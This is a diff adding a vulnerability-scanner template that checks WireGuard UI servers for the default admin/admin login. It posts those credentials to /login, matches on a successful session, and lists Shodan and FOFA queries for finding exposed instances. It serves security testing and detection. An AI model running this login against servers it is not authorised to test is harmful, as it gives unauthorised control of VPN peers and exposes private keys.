@@ -1,0 +1,46 @@
+id: wireguard-ui-default-login
+
+info:
+  name: WireGuard UI - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    WireGuard UI uses the username admin with the password admin when WGUI_USERNAME and WGUI_PASSWORD are not set, which is the default of the Docker image and the binary. An attacker who logs in with these credentials can add peers, download client configurations with private keys and change the WireGuard server settings.
+  reference:
+    - https://github.com/ngoduykhanh/wireguard-ui/blob/v0.6.2/util/config.go
+    - https://github.com/ngoduykhanh/wireguard-ui#environment-variables
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: ngoduykhanh
+    product: wireguard-ui
+    shodan-query: http.title:"WireGuard UI"
+    fofa-query: title="WireGuard UI"
+  tags: wireguard-ui,wireguard,vpn,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"{{username}}","password":"{{password}}","rememberMe":false}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"status\"\\s*:\\s*true", body)'
+          - 'contains(body, "Logged in successfully")'
+          - 'contains(header, "session_token=")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
